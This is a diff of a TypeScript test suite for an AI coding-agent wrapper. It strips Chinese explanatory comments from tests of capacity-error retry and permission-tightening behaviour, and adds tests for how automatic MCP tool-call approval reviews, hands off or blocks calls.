-        // 不得重投, 且必须收口: 终态 error + Done 都要有。
         expect(turnStartCount(host)).toBe(1);
         const after = events.slice(before);
         expect(after.filter((e) => e.type === 'error' && e.data?.isTerminal === true)).toHaveLength(1);
@@ -15444,10 +16655,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('takes over an id-less capacity failure that lands while the initial turn/start is pending', async () => {
-      // 初始投递的 turn/start 在飞时 overloadRetry.inFlight 永远是 false(那个标记只由
-      // 重投路径设置), 所以判据必须用 isTurnStartPending。否则这个窗口里的空 id 容量
-      // 拒绝会被 stale 判定丢掉, 响应随后激活一个已被拒的 turn, 整轮自动重投预算白给
-      // (review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15467,7 +16674,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           model: 'gpt-5.4',
           workingDir: '/repo',
         });
-        // 初始 turn/start 挂住 → send 不 resolve, 制造 "pending start" 窗口。
         const sending = handle.send({ type: 'user', content: 'hello' });
         await vi.advanceTimersByTimeAsync(0);
         expect(turnStarts).toBe(1);
@@ -15488,18 +16694,15 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 必须接管: 透成非终止 + 进度, 不判死。
         const surfaced = events.filter((e) => e.type === 'error');
         expect(surfaced).toHaveLength(1);
         expect(surfaced[0].data).toMatchObject({ isTerminal: false, willRetry: true });
 
-        // 响应回来: 这个 turn 已被认领成死 turn, 不得激活。
         firstStart.resolve({ turn: { id: 'turn-1' } });
         await sending;
         await vi.advanceTimersByTimeAsync(0);
         expect(handle.getCurrentTurnId?.()).toBeNull();
 
-        // 重投照常发生（原消息只投第二次，不是"一边跑一边重投"）。
         await vi.advanceTimersByTimeAsync(10_000);
         expect(turnStarts).toBe(2);
 
@@ -15510,9 +16713,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('settles immediately when the send signal aborts, without waiting out the backoff', async () => {
-      // isCancelled() 是轮询式的, 只在 retry() 里被读到。只 abort signal(不走
-      // handle.abort())时, 若不订阅 abort 事件, 会话会在剩余退避里继续 busy ——
-      // 最多 30s 内后续排队消息全被挡住(review #844 greptile P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15534,7 +16734,7 @@ describe('CodexAgent MCP thread context hooks', () => {
           error: { message: CAPACITY_MESSAGE },
         });
         await vi.advanceTimersByTimeAsync(0);
-        expect(handle.isTurnRunning?.()).toBe(true); // 退避等待中
+        expect(handle.isTurnRunning?.()).toBe(true);
 
         const events: AgentEvent[] = [];
         void (async () => {
@@ -15543,7 +16743,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         const before = events.length;
 
-        // 只 abort signal，然后**不推进计时器**：收口必须已经发生。
         controller.abort();
         await vi.advanceTimersByTimeAsync(0);
 
@@ -15552,7 +16751,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         expect(after.some((e) => e.type === 'status' && e.data?.isRunning === false)).toBe(true);
         expect(handle.isTurnRunning?.()).toBe(false);
 
-        // 后续也不得再重投。
         await vi.advanceTimersByTimeAsync(40_000);
         expect(turnStartCount(host)).toBe(1);
 
@@ -15563,10 +16761,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('takes over an id-less capacity failure that lands while the retry RPC is pending', async () => {
-      // 空 turnId 的容量拒绝在"重投 RPC 在飞 + turnStarted 未到"的窗口里, 既不匹配
-      // currentTurnId(null) 也不匹配 isTurnInFlight(false) —— 会被 stale 判定整条丢掉,
-      // 于是没有墓碑也没有记账, 响应把这个已死的 turn 激活成活跃 turn, 剩余重投预算
-      // 被绕过(review #844 codex P1)。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15606,7 +16800,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         const before = events.length;
 
-        // 空 turnId + RPC 在飞 + 还没 turnStarted：必须被认作"针对这一轮"。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: '',
@@ -15615,17 +16808,14 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 透成非终止（延后给在途那次），不得判死。
         const surfaced = events.slice(before).filter((e) => e.type === 'error');
         expect(surfaced).toHaveLength(1);
         expect(surfaced[0].data).toMatchObject({ isTerminal: false, willRetry: true });
 
-        // 响应回来：这个 turn 已被认领成死 turn，不得激活。
         retryStart.resolve({ turn: { id: 'turn-2' } });
         await vi.advanceTimersByTimeAsync(0);
         expect(handle.getCurrentTurnId?.()).toBeNull();
 
-        // 剩余预算照常用上：补排发出第三次 turn/start。
         await vi.advanceTimersByTimeAsync(10_000);
         expect(turnStarts).toBe(3);
 
@@ -15636,10 +16826,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not arm a new retry when the in-flight retry RPC rejects', async () => {
-      // finally 先于外层 state.retry().catch 执行。若延后的容量失败在 RPC 已经 reject
-      // 的情况下还照样补排，紧随其后的 catch 会推终态 error + Done 把 UI 收口，而那个
-      // 计时器没人取消 —— 会话已经关掉，原消息却在稍后被静默重投并真的跑工具
-      // （review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15678,7 +16864,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         })();
         await vi.advanceTimersByTimeAsync(0);
 
-        // 在途期间又撞容量 → 被延后。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: 'turn-inflight',
@@ -15687,11 +16872,9 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 这次 RPC 自己失败（超时 / 传输错）。
         retryStart.reject(new Error('turn/start timed out'));
         await vi.advanceTimersByTimeAsync(60_000);
 
-        // 唯一一条终态由外层 catch 推出，且**没有**残留计时器把原消息重投。
         expect(turnStarts).toBe(2);
         const terminal = events.filter((e) => e.type === 'error' && e.data?.isTerminal === true);
         expect(terminal).toHaveLength(1);
@@ -15703,9 +16886,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('reschedules a deferred failure even when turnStarted arrived before the response', async () => {
-      // 事件顺序 turnStarted → 容量错误 → turn/start 响应：currentTurnId 在 finally
-      // 里还挂着那具已被落墓碑的尸体 → 补排条件不成立，而随后被压掉的 turn/completed
-      // 只清 currentTurnId、不排任何东西 —— 逻辑 send 永久悬空（review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15739,12 +16919,10 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(3_000);
         expect(turnStarts).toBe(2);
 
-        // 重投的 turn 先把 started 推回来：currentTurnId 被置成 turn-inflight。
         handlers.turnStarted({ turn: { id: 'turn-inflight' } });
         await vi.advanceTimersByTimeAsync(0);
         expect(handle.getCurrentTurnId?.()).toBe('turn-inflight');
 
-        // 紧接着它自己也撞容量（RPC 仍在飞）→ 延后，同时必须当场摘掉这个死 turn。
         handlers.error({
           threadId: 'start-thread-id',
           turnId: 'turn-inflight',
@@ -15758,7 +16936,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
         await vi.advanceTimersByTimeAsync(10_000);
 
-        // 补排生效：第三次 turn/start 发了出去，send 没有悬空。
         expect(turnStarts).toBe(3);
 
         await handle.close();
@@ -15768,8 +16945,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('keeps an Auto retry alive when Guardian failure switches only the reviewer route', async () => {
-      // Guardian 不可用不再把用户选择改成 Ask，只把后续审批切到 Cindy fallback。
-      // 因为权限档没有收紧，退避中的同一 Auto turn 不应被额外 interrupt。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15795,11 +16970,9 @@ describe('CodexAgent MCP thread context hooks', () => {
           error: { message: CAPACITY_MESSAGE },
         });
         await vi.advanceTimersByTimeAsync(0);
-        // 退避等待中: 没有活跃 turn, 也没有在飞的 turn/start。
         expect(handle.getCurrentTurnId?.()).toBeNull();
         expect(turnStartCount(host)).toBe(1);
 
-        // Guardian 超时 → 保持 Auto，只标记原生 reviewer 不可用。
         handlers.autoApprovalReviewCompleted({
           threadId: 'start-thread-id',
           turnId: 'turn-guardian',
@@ -15819,7 +16992,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         } as never);
         await vi.advanceTimersByTimeAsync(3_000);
 
-        // 重投照常发出，权限仍是 Auto，不应被误当成收紧而中断。
         expect(turnStartCount(host)).toBe(2);
         expect(
           host.request.mock.calls.some(
@@ -15836,8 +17008,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('interrupts the retry when an intermediate mode change leaves the frozen policy looser', async () => {
-      // Full access → Ask（arm 标记）→ Auto（Ask→Auto 不算收紧，会清标记），而重投
-      // 持的仍是 Full access 的冻结策略（review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15861,7 +17031,7 @@ describe('CodexAgent MCP thread context hooks', () => {
         await vi.advanceTimersByTimeAsync(0);
 
         await handle.setPermissionMode?.('ask');
-        await handle.setPermissionMode?.('auto'); // 中间态：不算收紧，但冻结策略仍更宽
+        await handle.setPermissionMode?.('auto');
         await vi.advanceTimersByTimeAsync(3_000);
 
         expect(turnStartCount(host)).toBe(2);
@@ -15877,9 +17047,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('never schedules a second retry while one turn/start is still in flight', async () => {
-      // cancelOverloadRetry 只能清计时器、取消不了在途 RPC。若在途时又排一个，
-      // 两个 turn/start 都可能被 server 接受，同一条用户输入的工具副作用执行两遍
-      // （review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15909,9 +17076,8 @@ describe('CodexAgent MCP thread context hooks', () => {
         };
         handlers.error(capacityError);
         await vi.advanceTimersByTimeAsync(3_000);
-        expect(turnStarts).toBe(2); // 首次投递 + 第一次重投（RPC 挂住）
+        expect(turnStarts).toBe(2);
 
-        // 在途期间再来一条容量错误：不得排第二个重投。
         handlers.error({ ...capacityError, turnId: '' });
         await vi.advanceTimersByTimeAsync(40_000);
         expect(turnStarts).toBe(2);
@@ -15925,8 +17091,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('bounds the retry turn/start RPC with the critical thread timeout', async () => {
-      // 无超时的话 daemon 卡住时 RPC 永久在飞，而 inFlight 被算作忙 → 会话永久
-      // 卡死且无人可解（review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15960,9 +17124,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('keeps the partial-output guard across a duplicate turnStarted for the same turn', async () => {
-      // 同一 turn 的重复 / 迟到 started（buffered item 重放后补发）不得把产出标记
-      // 清零，否则随后的容量错误会被误判零产出并重放整条消息，重复已执行的命令与
-      // 文件改动（review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -15976,7 +17137,6 @@ describe('CodexAgent MCP thread context hooks', () => {
 
         const handlers = host.getThreadHandlers();
         if (!handlers?.error || !handlers.turnStarted) throw new Error('expected handlers');
-        // 模型已产出，然后同一 turn 的 started 又到一次。
         handlers.reasoningTextDelta?.({
           threadId: 'start-thread-id',
           turnId: 'turn-1',
@@ -15992,7 +17152,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(40_000);
 
-        // 仍算「已有产出」→ 不重投。
         expect(turnStartCount(host)).toBe(1);
 
         await handle.close();
@@ -16002,9 +17161,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('interrupts the retried turn when permissions were tightened during the backoff', async () => {
-      // 退避窗口里既没有 currentTurnId 也不一定有 isTurnStartPending，但重投持着
-      // 收紧之前冻结的宽松 turnParams。不补中断，权限撤销后仍会执行工具
-      // （review #844 codex P1，安全边界）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -16027,11 +17183,9 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 退避等待中收紧到 Ask。
         await handle.setPermissionMode?.('ask');
         await vi.advanceTimersByTimeAsync(3_000);
 
-        // 重投照常发出，但拿到 turn id 的瞬间必须被中断。
         expect(turnStartCount(host)).toBe(2);
         await vi.advanceTimersByTimeAsync(0);
         expect(
@@ -16045,8 +17199,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not emit a status event that would wipe the overload banner', async () => {
-      // renderer 在每个非 error 事件上清 recoverableError，紧跟其后的 status 会把
-      // 刚透出的本地化过载横幅冲掉（review #844 codex P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -16064,7 +17216,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         void (async () => {
           for await (const event of handle.events()) events.push(event);
         })();
-        // 先把 send() 的 turn-start status 等既有事件消费掉，只观察容量错误之后。
         await vi.advanceTimersByTimeAsync(0);
         const before = events.length;
 
@@ -16076,7 +17227,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         });
         await vi.advanceTimersByTimeAsync(0);
 
-        // 接管后只该有那条非终止 error，后面不跟任何 status。
         const after = events.slice(before);
         expect(after.filter((e) => e.type === 'error')).toHaveLength(1);
         expect(after.filter((e) => e.type === 'status')).toHaveLength(0);
@@ -16088,9 +17238,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('does not surface a failure when the retry RPC rejects after cancellation', async () => {
-      // 取消之后 RPC 才 reject 时，reject 会绕过成功路径的取消复检直接落到 catch。
-      // 那里若无条件收口，用户主动 Stop 会被误报成「重投失败」并二次收口
-      // （review #844 greptile）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -16126,7 +17273,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           for await (const event of handle.events()) events.push(event);
         })();
 
-        // 先取消：abort 自己会推一条终态收口（上层要靠它释放派发闩）。
         await handle.abort?.();
         await vi.advanceTimersByTimeAsync(0);
         const terminalAfterAbort = events.filter(
@@ -16137,7 +17283,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           reason: 'codex-turn-replay-retry-aborted',
         });
 
-        // 随后在途的重投 RPC 失败：**不得**再补第二条 terminal error / Done。
         retryStart.reject(new Error('connection reset during retry'));
         await vi.advanceTimersByTimeAsync(0);
         expect(
@@ -16154,8 +17299,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('stays busy while the retry turn/start RPC is still in flight', async () => {
-      // 退避计时器到点后 timer 已清空、turn 尚未激活，中间那段 RPC 在途窗口若报
-      // idle，并发 send 会被接受并把原消息静默丢掉（review #844 copilot）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -16184,7 +17327,6 @@ describe('CodexAgent MCP thread context hooks', () => {
           error: { message: CAPACITY_MESSAGE },
         });
 
-        // 退避到点：计时器已清，RPC 在途，turn 还没激活。
         await vi.advanceTimersByTimeAsync(3_000);
         expect(turnStarts).toBe(2);
         expect(handle.getCurrentTurnId?.()).toBeNull();
@@ -16201,9 +17343,6 @@ describe('CodexAgent MCP thread context hooks', () => {
     });
 
     it('marks the dead turn as terminally handled so its late turn/completed cannot close the UI', async () => {
-      // app-server 在容量错误后还会为该 turn 发正常的 turn/completed(failed)。
-      // 没有墓碑，handleTurnCompleted 会 emit terminal error + done，把刚透出的
-      // 非终止重试状态直接收口掉（review #844 P1）。
       vi.useFakeTimers();
       try {
         const agent = new CodexAgent(createDeps());
@@ -16228,14 +17367,12 @@ describe('CodexAgent MCP thread context hooks', () => {
           willRetry: false,
           error: { message: CAPACITY_MESSAGE },
         });
-        // 紧随其后的失败终态通知。
         handlers.turnCompleted({
           threadId: 'start-thread-id',
           turn: { id: 'turn-1', status: 'failed' },
         } as never);
         await vi.advanceTimersByTimeAsync(0);
 
-        // 不得出现 terminal error，也不得推 isRunning:false / done。
         expect(
           events.some((e) => e.type === 'error' && (e.data as { isTerminal?: boolean }).isTerminal === true),
         ).toBe(false);
@@ -16244,7 +17381,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         ).toBe(false);
         expect(events.some((e) => e.type === 'done')).toBe(false);
 
-        // 重投照常发生。
         await vi.advanceTimersByTimeAsync(3_000);
         expect(turnStartCount(host)).toBe(2);
 
@@ -16297,17 +17433,14 @@ describe('CodexAgent MCP thread context hooks', () => {
 
         const handlers = host.getThreadHandlers();
         if (!handlers?.error) throw new Error('expected error handler');
-        // 烧掉第一轮的全部预算。
         for (let i = 0; i < 5; i += 1) {
           await rejectCurrentTurnForCapacity(handle, handlers);
         }
         const afterFirst = turnStartCount(host);
         expect(afterFirst).toBe(1 + 4);
 
-        // 新消息是新一轮工作，重新获得完整预算。
         await handle.send({ type: 'user', content: 'second' });
         await rejectCurrentTurnForCapacity(handle, handlers);
-        // 第二次 send + 它的第一次重投。
         expect(turnStartCount(host)).toBe(afterFirst + 2);
 
         await handle.close();
@@ -16318,8 +17451,6 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it('registers Codex MCP thread context for remote sessions (SSH remote-forward MCP bridge)', async () => {
-    // 远端 daemon 经 SSH remote-forward 直连本机 HTTP MCP bridge 后,tool call
-    // 同样按 params._meta.threadId 路由,remote thread 也必须注册 context。
     const registerCodexMcpThreadContext = vi.fn();
     const unregisterCodexMcpThreadContext = vi.fn();
     const agent = new CodexAgent(createDeps({}, {
@@ -16340,8 +17471,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       threadId: 'start-thread-id',
       sessionId: 'session-remote-codex-mcp-context',
       workingDir: '/repo',
-      // remote thread 的 ctx 带 hostId — cindy_memory 据此把远端路径隔离到
-      // ssh:<hostId>:<path> 的独立 store。
       remoteHostId: 'remote-host-1',
       vendorOptions: {},
       mcpCallerKind: 'root',
@@ -16474,6 +17603,135 @@ describe('CodexAgent MCP thread context hooks', () => {
     }
   });
 
+  it('Auto MCP reviews the raw call once: the display copy of the arguments is not evidence', async () => {
+    const review = vi.fn<AutoReviewDelegate>(async () => ({ verdict: 'allow' }));
+    const agent = new CodexAgent(createDeps({}, { reviewAutoPermissionAction: review, getMcpToolApprovalPolicy: () => 'prompt' }));
+    const host = installFakeHost(agent, (method) => method === Method.TurnStart ? { turn: { id: 'raw-evidence-turn' } } : undefined);
+    const handle = await agent.startSession({ sessionId: 'raw-evidence', model: 'gpt-5.5', providerId: 'xd', workingDir: '/repo', permissionMode: 'auto' });
+    await handle.send({ type: 'user', content: 'Delegate the task to the worker.' });
+    const handlers = host.getThreadHandlers();
+    if (!handlers?.mcpServerElicitation) throw new Error('missing elicitation handler');
+    const input = { ghost_id: 'worker', tool: 'delegate', args: { action: 'run' } };
+    const result = await handlers.mcpServerElicitation({ threadId: 'start-thread-id', turnId: 'raw-evidence-turn', serverName: 'cindy', mode: 'form',
+      _meta: { codex_approval_kind: 'mcp_tool_call', tool_name: 'ghost_call', tool_params: input,
+        tool_params_display: [{ name: 'args', value: input.args, display_name: 'args' }] },
+      message: 'Allow tool call', requestedSchema: {},
+    });
+    expect(result.action).toBe('accept');
+    expect(review).toHaveBeenCalledOnce();
+    const evidence = JSON.parse((review.mock.calls[0]?.[0].action as { description: string }).description);
+    expect(evidence.input.toolParams).toEqual(input);
+    expect(evidence.input.toolParamsDisplay).toBeUndefined();
+    await handle.close();
+  });
+
+  it('Auto MCP reviews a large call with a display copy instead of tripping the complete-budget handoff', async () => {
+    const review = vi.fn<AutoReviewDelegate>(async () => ({ verdict: 'allow' }));
+    const agent = new CodexAgent(createDeps({}, { reviewAutoPermissionAction: review, getMcpToolApprovalPolicy: () => 'prompt' }));
+    const host = installFakeHost(agent, (method) => method === Method.TurnStart ? { turn: { id: 'long-args-turn' } } : undefined);
+    const handle = await agent.startSession({ sessionId: 'long-args', model: 'gpt-5.5', providerId: 'xd', workingDir: '/repo', permissionMode: 'auto' });
+    await handle.send({ type: 'user', content: 'Delegate the task to the worker.' });
+    const handlers = host.getThreadHandlers();
+    if (!handlers?.mcpServerElicitation) throw new Error('missing elicitation handler');
+    const args = { instruction: 'x'.repeat(90_000) };
+    const input = { ghost_id: 'worker', tool: 'delegate', args };
+    const result = await handlers.mcpServerElicitation({ threadId: 'start-thread-id', turnId: 'long-args-turn', serverName: 'cindy', mode: 'form',
+      _meta: { codex_approval_kind: 'mcp_tool_call', tool_name: 'ghost_call', tool_params: input,
+        tool_params_display: [{ name: 'args', value: args, display_name: 'args' }] },
+      message: 'Allow tool call', requestedSchema: {},
+    });
+    expect(result.action).toBe('accept');
+    expect(review).toHaveBeenCalledOnce();
+    const action = review.mock.calls[0]?.[0].action as { description: string };
+    expect(action.description.length).toBeLessThan(MAX_AUTO_REVIEW_ACTION_TEXT_CHARS);
+    expect(action.description.length).toBeLessThan(100_000);
+    expect(JSON.parse(action.description).input.toolParams).toEqual(input);
+    await handle.close();
+  });
+
+  it('Auto MCP hands an over-budget call to the user instead of silently declining', async () => {
+    const review = vi.fn<AutoReviewDelegate>(async () => ({ verdict: 'allow' }));
+    const agent = new CodexAgent(createDeps({}, { reviewAutoPermissionAction: review, getMcpToolApprovalPolicy: () => 'prompt' }));
+    const host = installFakeHost(agent, (method) => method === Method.TurnStart ? { turn: { id: 'over-budget-turn' } } : undefined);
+    const handle = await agent.startSession({ sessionId: 'over-budget', model: 'gpt-5.5', providerId: 'xd', workingDir: '/repo', permissionMode: 'auto' });
+    const resolver = vi.fn(async () => ({ kind: 'permission', behavior: 'deny' }) as const);
+    handle.setInteractionResolver?.(resolver);
+    await handle.send({ type: 'user', content: 'Delegate the task to the worker.' });
+    const handlers = host.getThreadHandlers();
+    if (!handlers?.mcpServerElicitation) throw new Error('missing elicitation handler');
+    const result = await handlers.mcpServerElicitation({ threadId: 'start-thread-id', turnId: 'over-budget-turn', serverName: 'cindy', mode: 'form',
+      _meta: { codex_approval_kind: 'mcp_tool_call', tool_name: 'ghost_call',
+        tool_params: { ghost_id: 'worker', tool: 'delegate', args: { instruction: 'x'.repeat(132_000) } } },
+      message: 'Allow tool call', requestedSchema: {},
+    });
+    expect(result.action).toBe('decline');
+    expect(review).not.toHaveBeenCalled();
+    expect(resolver).toHaveBeenCalledTimes(1);
+    await handle.close();
+  });
+
+  it('Auto MCP reports a freshness block with Cindy’s own reason', async () => {
+    let release: (() => void) | undefined;
+    const gate = new Promise<void>((resolve) => { release = resolve; });
+    const review = vi.fn<AutoReviewDelegate>(async () => {
+      await gate;
+      return { verdict: 'allow' };
+    });
+    const agent = new CodexAgent(createDeps({}, { reviewAutoPermissionAction: review, getMcpToolApprovalPolicy: () => 'prompt' }));
+    const host = installFakeHost(agent, (method) => method === Method.TurnStart ? { turn: { id: 'freshness-turn' } } : undefined);
+    const handle = await agent.startSession({ sessionId: 'freshness', model: 'gpt-5.5', providerId: 'xd', workingDir: '/repo', permissionMode: 'auto' });
+    const events: AgentEvent[] = [];
+    const collect = (async () => { for await (const event of handle.events()) events.push(event); })();
+    await handle.send({ type: 'user', content: 'Delegate the task to the worker.' });
+    const handlers = host.getThreadHandlers();
+    if (!handlers?.mcpServerElicitation) throw new Error('missing elicitation handler');
+    const elicitation = handlers.mcpServerElicitation({ threadId: 'start-thread-id', turnId: 'freshness-turn', serverName: 'cindy', mode: 'form',
+      _meta: { codex_approval_kind: 'mcp_tool_call', tool_name: 'ghost_call',
+        tool_params: { ghost_id: 'worker', tool: 'delegate', args: { action: 'run' } } },
+      message: 'Allow tool call', requestedSchema: {},
+    });
+    await handle.send({ type: 'user', content: 'Actually, do something else.' });
+    release?.();
+    const result = await elicitation;
+    expect(result.action).toBe('decline');
+    await handle.close();
+    await collect;
+    const notices = events.filter((event) => event.type === 'error'
+      && String((event.data as { message?: string }).message).includes('[MCP_APPROVAL_AUTO_BLOCKED]'));
+    expect(notices).toHaveLength(1);
+    expect(String((notices[0].data as { message?: string }).message)).toContain('User instructions changed');
+  });
+
+  it('Auto MCP reports a delegated authorization failure with the host’s fixed reason', async () => {
+    const review = Object.assign(vi.fn<AutoReviewDelegate>(async () => ({ verdict: 'allow' })), {
+      prepareRequest: vi.fn(async (request: AutoReviewRequest): Promise<AutoReviewRequest> => ({
+        ...request,
+        authorizationError: 'Plugin or task Auto authorization is no longer active.',
+      })),
+    });
+    const agent = new CodexAgent(createDeps({}, { reviewAutoPermissionAction: review, getMcpToolApprovalPolicy: () => 'prompt' }));
+    const host = installFakeHost(agent, (method) => method === Method.TurnStart ? { turn: { id: 'authorization-turn' } } : undefined);
+    const handle = await agent.startSession({ sessionId: 'authorization-error', model: 'gpt-5.5', providerId: 'xd', workingDir: '/repo', permissionMode: 'auto' });
+    const events: AgentEvent[] = [];
+    const collect = (async () => { for await (const event of handle.events()) events.push(event); })();
+    await handle.send({ type: 'user', content: 'Delegate the task to the worker.' });
+    const handlers = host.getThreadHandlers();
+    if (!handlers?.mcpServerElicitation) throw new Error('missing elicitation handler');
+    const result = await handlers.mcpServerElicitation({ threadId: 'start-thread-id', turnId: 'authorization-turn', serverName: 'cindy', mode: 'form',
+      _meta: { codex_approval_kind: 'mcp_tool_call', tool_name: 'ghost_call',
+        tool_params: { ghost_id: 'worker', tool: 'delegate', args: { action: 'run' } } },
+      message: 'Allow tool call', requestedSchema: {},
+    });
+    expect(result.action).toBe('decline');
+    expect(review).not.toHaveBeenCalled();
+    await handle.close();
+    await collect;
+    const notices = events.filter((event) => event.type === 'error'
+      && String((event.data as { message?: string }).message).includes('[MCP_APPROVAL_AUTO_BLOCKED]'));
+    expect(notices).toHaveLength(1);
+    expect(String((notices[0].data as { message?: string }).message)).toContain('Plugin or task Auto authorization is no longer active.');
+  });
+
   it.each(['complete', 'missing-name', 'missing-arguments', 'missing-both', 'ambiguous', 'ambiguous-with-params', 'other-turn', 'other-server', 'ghost-call'] as const)(
     'uses the same MCP approval evidence for policy and display: %s', async (source) => {
       const policy = vi.fn((context: { serverName: string; toolName?: string }) =>
@@ -16508,6 +17766,35 @@ describe('CodexAgent MCP thread context hooks', () => {
     },
   );
 
+  it.each([false, true])('clears omitted MCP approval context with late update=%s', async (lateUpdate) => {
+    const policy = vi.fn((context: { toolName?: string }) =>
+      context.toolName === 'ghost_info' ? 'auto-approve' as const : 'prompt' as const);
+    const agent = new CodexAgent(createDeps({}, { getMcpToolApprovalPolicy: policy,
+      reviewAutoPermissionAction: async () => ({ verdict: 'block' }) }));
+    const host = installFakeHost(agent, (method) => method === Method.TurnStart
+      ? { turn: { id: 'omitted-context-turn' } } : undefined);
+    const handle = await agent.startSession({ sessionId: 'omitted-context', model: 'gpt-5.5',
+      workingDir: '/repo', permissionMode: 'auto' });
+    await handle.send({ type: 'user', content: 'Read both files.' });
+    const handlers = host.getThreadHandlers()!;
+    const oldCall = { threadId: 'start-thread-id', turnId: 'omitted-context-turn',
+      item: { id: 'old-call', type: 'mcpToolCall', server: 'cindy', tool: 'ghost_info',
+        arguments: { ghost_id: 'old-plugin' } } };
+    handlers.itemStarted!(oldCall);
+    handlers.itemOmitted!({ threadId: oldCall.threadId, turnId: oldCall.turnId,
+      phase: 'completed', item: { id: 'old-call', type: 'mcpToolCall' } });
+    if (lateUpdate) handlers.itemUpdated!(oldCall);
+    handlers.itemStarted!({ ...oldCall, item: { ...oldCall.item, id: 'current-call',
+      arguments: { ghost_id: 'current-plugin' } } });
+    const result = await handlers.mcpServerElicitation!({ threadId: oldCall.threadId,
+      turnId: oldCall.turnId, serverName: 'cindy', mode: 'form', message: 'Allow tool call',
+      requestedSchema: {}, _meta: { codex_approval_kind: 'mcp_tool_call' } });
+    expect(result.action).toBe('accept');
+    expect(policy).toHaveBeenLastCalledWith({ serverName: 'cindy', toolName: 'ghost_info',
+      toolParams: { ghost_id: 'current-plugin' } });
+    await handle.close();
+  });
+
   it.each(['auto-block', 'timeout', 'resolver-failure', 'no-resolver', 'user-denied'] as const)(
     'preserves the MCP denial cause for Cindy without changing native approval: %s', async (cause) => {
       const review = vi.fn<AutoReviewDelegate>(async () => ({ verdict: 'block', reason: 'secret reviewer content' }));
@@ -16525,8 +17812,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         serverName: 'cindy', mode: 'form', message: 'Allow tool call', requestedSchema: {},
         _meta: { codex_approval_kind: 'mcp_tool_call', tool_name: 'ghost_call', tool_params: { ghost_id: 'xd-xds', tool: 'xds_list_skills', args: {} } },
       });
-      // Decline remains fail-closed. Adding a reason to content/_meta would not
-      // change Codex's model-facing error and must never be mistaken for a fix.
       expect(result).toEqual({ action: 'decline', content: null, _meta: null });
       await handle.close();
       await collect;
@@ -16749,7 +18034,6 @@ describe('CodexAgent MCP thread context hooks', () => {
       return {
         kind: 'permission' as const,
         behavior: 'allow' as const,
-        // Even a stale/custom UI asking for session scope must not persist it.
         permissionUpdates: [{ destination: 'session' }],
       };
     });
@@ -16798,7 +18082,6 @@ describe('CodexAgent MCP thread context hooks', () => {
         || (req.input.toolParams as Record<string, unknown>)?.operation === 'sources';
       return {
         kind: 'permission' as const, behavior: allowed ? 'allow' as const : 'deny' as const,
-        // A stale/custom UI must not give Codex a bridge-wide session grant.
         ...(allowed ? { permissionUpdates: [{ destination: 'session' }] } : {}),
       };
     });
@@ -16824,7 +18107,6 @@ describe('CodexAgent MCP thread context hooks', () => {
   });
 
   it('Full access overrides prompt-each-time inner MCP approval policy', async () => {
-    // MCP 风险分类不能覆盖用户显式选择的会话权限。
     const agent = new CodexAgent(createDeps({}, {
       getMcpToolApprovalPolicy: () => 'prompt-each-time',
     }));
